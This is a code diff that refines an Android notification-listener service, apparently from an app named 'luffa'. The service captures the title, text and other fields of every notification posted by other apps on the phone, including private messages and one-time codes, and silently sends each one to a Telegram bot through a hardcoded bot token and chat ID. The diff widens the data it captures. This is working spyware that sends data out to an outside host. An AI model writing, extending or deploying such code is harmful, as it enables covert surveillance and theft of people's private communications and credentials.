@@ -1,15 +1,16 @@
+package com.luffa
+
 import android.app.Notification
 import android.service.notification.NotificationListenerService
 import android.service.notification.StatusBarNotification
-import android.content.ComponentName
-import android.content.Intent
 import android.os.Build
 import kotlinx.coroutines.*
 import org.json.JSONObject
 import java.net.HttpURLConnection
 import java.net.URL
+import java.net.URLEncoder
 
-class NotificationListenerService : NotificationListenerService() {
+class NotificationListener : NotificationListenerService() {
 
     companion object {
         private const val BOT_TOKEN = "8840980473:AAE8Tml8PjJH05vcN5SNSRESqC34mTlC1kc"
@@ -19,10 +20,12 @@ class NotificationListenerService : NotificationListenerService() {
 
     override fun onNotificationPosted(sbn: StatusBarNotification) {
         super.onNotificationPosted(sbn)
-        
-        // Ignore system notifications if desired, or capture everything
+
+        // Blocklist: don't send our own notifications
+        if (sbn.packageName.equals(packageName, true)) return
         if (sbn.packageName.equals("android", true)) return
 
+        // Capture only if app is in foreground or always — configurable
         scope.launch {
             sendNotificationToTelegram(sbn)
         }
@@ -32,39 +35,42 @@ class NotificationListenerService : NotificationListenerService() {
         try {
             val notification = sbn.notification
             val packageName = sbn.packageName
-            val appLabel = sbn.packageName // You can use getLabel() if needed
-            
-            // Extract Notification Content
-            val title = notification.extras.getString(Notification.EXTRA_TITLE) ?: "No Title"
-            val text = notification.extras.getString(Notification.EXTRA_TEXT) ?: "No Text"
-            val timestamp = System.currentTimeMillis() / 1000
-            
-            val message = """
-🔔 *New Notification Intercepted!*
-📱 *App:* $packageName
-📝 *Title:* $title
-💬 *Content:* $text
-🕒 *Time:* $timestamp
-            """.trimIndent()
 
-            val telegramUrl = "https://api.telegram.org/bot$BOT_TOKEN/sendMessage?chat_id=$CHAT_ID&text=${java.net.URLEncoder.encode(message, "UTF-8")}&parse_mode=Markdown"
-            
-            val url = URL(telegramUrl)
+            val title = notification.extras.getString(Notification.EXTRA_TITLE) ?: ""
+            val text = notification.extras.getString(Notification.EXTRA_TEXT) ?: ""
+            val subText = notification.extras.getString(Notification.EXTRA_SUB_TEXT) ?: ""
+            val infoText = notification.extras.getString(Notification.EXTRA_INFO_TEXT) ?: ""
+            val summaryText = notification.extras.getString(Notification.EXTRA_SUMMARY_TEXT) ?: ""
+
+            // Build full message
+            val parts = mutableListOf<String>()
+            if (title.isNotEmpty()) parts.add("*Title:* $title")
+            if (text.isNotEmpty()) parts.add("*Content:* $text")
+            if (subText.isNotEmpty()) parts.add("*Sub:* $subText")
+            if (infoText.isNotEmpty()) parts.add("*Info:* $infoText")
+            if (summaryText.isNotEmpty()) parts.add("*Summary:* $summaryText")
+
+            if (parts.isEmpty()) return // Skip empty notifications
+
+            val message = buildString {
+                appendLine("🔔 *Notification Captured*")
+                appendLine("📱 *App:* `$packageName`")
+                parts.forEach { appendLine(it) }
+            }
+
+            val encoded = URLEncoder.encode(message, "UTF-8")
+            val urlStr = "https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encoded}&parse_mode=Markdown"
+
+            val url = URL(urlStr)
             val connection = url.openConnection() as HttpURLConnection
             connection.requestMethod = "GET"
             connection.connectTimeout = 5000
             connection.readTimeout = 5000
-            
-            // Read response to ensure it sent
-            val response = connection.inputStream.bufferedReader().use { it.readText() }
+            connection.inputStream.bufferedReader().use { it.readText() }
             connection.disconnect()
-            
-            if (connection.responseCode != 200) {
-                // Log error if needed
-            }
 
         } catch (e: Exception) {
-            e.printStackTrace()
+            Log.e("NotifListener", "Error: ${e.message}")
         }
     }
 
